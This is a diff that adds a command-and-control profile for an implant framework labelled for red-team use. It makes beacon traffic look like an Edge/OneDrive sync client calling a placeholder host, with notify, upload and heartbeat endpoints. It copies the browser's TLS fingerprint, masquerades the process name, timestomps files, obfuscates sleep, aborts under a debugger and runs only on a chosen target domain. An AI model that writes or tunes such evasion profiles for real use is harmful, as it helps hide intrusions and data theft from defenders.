@@ -1,0 +1,48 @@
+# Malleable-C2 profile (ADV-6) — load with:  rascal -profile onedrive-sync.yaml
+# or bake it into the rascal at build time:  kitgen generate --profile onedrive-sync.yaml ...
+#
+# OneDrive-sync cover story. Pairs naturally with the matching nim-loader on-disk
+# disguise so the network cover and the dropped-file cover agree end-to-end:
+#   kitgen generate --mode nim-loader --profile onedrive-sync.yaml --loader-disguise onedrive ...
+# The beacon looks like an Edge/OneDrive sync client fronted by a Microsoft-ish
+# host; the loader drops OneDrive.Sync.dat and runs OneDriveStandaloneUpdater.exe.
+# AUTHORIZED RED-TEAM USE ONLY.
+name: onedrive-sync
+desc: OneDrive/Edge-fingerprinted beacon fronted behind a Microsoft-style sync host
+
+network:
+  # Edge UA + edge TLS ClientHello, kept coherent so the JA3/JA4 matches the UA.
+  user_agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.0.0 Safari/537.36 Edg/126.0.0.0"
+  tls_hello: edge               # chrome|firefox|safari|edge|ios|randomized
+  headers:
+    Accept-Language: "en-US,en;q=0.9"
+    X-Ms-Sync-Version: "3.0"
+
+  # Callback shaping (these have rascal flags; CLI overrides win).
+  poll_url: "https://sync.example-cdn.com/odc/v2.1/notify"
+  endpoints:
+    - "/odc/v2.1/notify"
+    - "/odc/v2.1/upload"
+    - "/odc/v2.1/heartbeat"
+  tls_mimic_sni: "sync.example-cdn.com"
+
+  # Timing / jitter (milliseconds) — a sync client polls fairly often.
+  poll_min_ms: 8000
+  poll_max_ms: 45000
+
+# Host posture (honoured per-platform; see RestGaps / the Evasion wiki page).
+disguise:
+  process_name: "OneDriveStandaloneUpdater.exe"
+  scrub_argv: true
+  timestomp: true
+  timestomp_ref: "C:\\Windows\\System32\\kernel32.dll"
+
+runtime:
+  sleep_obfuscation: true
+  scrub_transient_buffers: true
+
+# Gate execution to the intended target (aborts before any beaconing on a miss).
+keying:
+  require_domain_suffix: "corp.example.com"
+  min_cpus: 2
+  abort_if_debugged: true
